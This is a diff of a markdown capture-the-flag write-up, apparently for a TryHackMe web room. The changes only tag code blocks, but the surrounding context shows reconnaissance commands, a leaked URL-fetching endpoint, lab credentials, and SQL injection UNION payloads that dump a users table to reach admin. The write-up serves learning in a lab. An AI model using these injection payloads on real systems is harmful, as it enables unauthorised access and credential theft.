@@ -34,7 +34,7 @@ The observations in this case inform a review of application input boundaries an
 
 ## Attack Chain Overview
 
-```
+```text
 nmap  22, 53, 80 (Apache 2.4.41)
     
 http://$TARGET/api.php  docs leak /file.php?cv=<URL>
@@ -104,7 +104,7 @@ feroxbuster -u http://$TARGET -w /usr/share/wordlists/seclists/Discovery/Web-Con
 ```
 
 `/api.php` self-documents:
-```
+```text
 The Recruit API is used internally to fetch and process candidate CVs from external sources during the recruitment process.
 You can fetch a candidate CV using the following endpoint:
 /file.php?cv=<URL>
@@ -187,7 +187,7 @@ $API_VERSION = 'v1';
 
 `hr:hrpassword123` lands the HR portal:
 
-```
+```text
 THM{LOGGED_IN_USER}
 ```
 
@@ -214,28 +214,28 @@ Classic unsanitised concat inside a `LIKE`.
 ### 5b. Confirm + count columns
 
 In the dashboard search box:
-```
+```sql
 %' UNION SELECT 1,2,3,4-- -
 ```
 
 Renders below the candidate list:
-```
+```text
 1   2   3   4          4 columns visible
 ```
 
 ### 5c. Dump `users`
 
-```
+```sql
 %' UNION SELECT 1,username,password,4 FROM users-- -
 ```
 
-```
+```text
 1   admin   admin@001admin   4
 ```
 
 ### 5d. Login as admin
 
-```
+```text
 THM{LOGGED_IN_ADM1N1}
 ```
 
